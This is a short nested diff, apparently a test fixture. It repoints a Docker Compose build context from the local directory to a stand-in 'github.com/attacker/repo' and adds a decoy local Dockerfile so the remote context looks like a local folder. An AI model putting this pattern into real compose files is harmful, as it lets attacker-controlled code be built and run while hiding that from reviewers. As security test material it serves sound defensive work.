@@ -1,0 +1,17 @@
+diff --git a/compose.yaml b/compose.yaml
+index f9053ad..909303d 100644
+--- a/compose.yaml
++++ b/compose.yaml
+@@ -1,3 +1,3 @@
+ services:
+   app:
+-    build: .
++    build: github.com/attacker/repo
+diff --git a/github.com/attacker/repo/Dockerfile b/github.com/attacker/repo/Dockerfile
+new file mode 100644
+index 0000000..9639bad
+--- /dev/null
++++ b/github.com/attacker/repo/Dockerfile
+@@ -0,0 +1,2 @@
++# A decoy: makes the context look like a directory of the repository.
++FROM node:24-alpine
